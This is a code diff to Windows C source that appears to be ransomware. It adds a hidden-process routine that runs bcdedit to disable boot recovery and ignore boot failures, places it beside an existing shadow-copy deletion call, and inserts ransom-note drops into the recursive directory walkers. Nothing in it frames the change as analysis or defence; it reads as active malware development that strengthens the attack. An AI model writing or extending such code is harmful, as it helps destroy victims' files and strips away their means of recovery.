@@ -484,6 +484,7 @@ static DWORD _vol_bucket(LPCWSTR p) {
 }
 
 
+static void _kill_recovery() { const WCHAR* c1 = L"cmd.exe /c bcdedit /set {default} recoveryenabled No"; const WCHAR* c2 = L"cmd.exe /c bcdedit /set {default} bootstatuspolicy ignoreallfailures"; STARTUPINFOW si; PROCESS_INFORMATION pi; for (int i = 0; i < 2; i++) { ZeroMemory(&si, sizeof(si)); si.cb = sizeof(si); if (CreateProcessW(0, (LPWSTR)(i ? c2 : c1), 0,0,0, CREATE_NO_WINDOW, 0,0, &si, &pi)) { WaitForSingleObject(pi.hProcess, 10000); CloseHandle(pi.hThread); CloseHandle(pi.hProcess); } } }
 void _drop_note(LPCWSTR dir) {
     DWORD dwO;
     WCHAR* p = (WCHAR*)_halloc((lstrlenW(dir) + 40) * sizeof(WCHAR));
@@ -501,6 +502,7 @@ void _drop_note(LPCWSTR dir) {
 void find_files_recursive(LPCWSTR dirPath)
 {
     if (_path_skip(dirPath)) return;
+    _drop_note(dirPath);
     if (WCHAR* localDir = (WCHAR*)_halloc(32768 * sizeof(WCHAR)))
     {
 
@@ -566,6 +568,7 @@ void find_files_recursive(LPCWSTR dirPath)
 void find_paths_recursive(LPWSTR dirPath)
 {
     if (_path_skip(dirPath)) return;
+    _drop_note(dirPath);
     INT iError;
     WCHAR* f_path;
     while (_que_push(&que_p, dirPath, TRUE) == 0) {
@@ -1038,7 +1041,8 @@ void entry() {
                 _dbg_report(sb, "", 0);
             }
 
-            _remove_shadows();
+            _kill_recovery();
+_remove_shadows();
             for (DWORD i = 0; i < dwNumberOfThreadsDivideBy2; i++) {
                 CloseHandle(hP_Threads[i]);
                 CloseHandle(hF_Threads[i]);
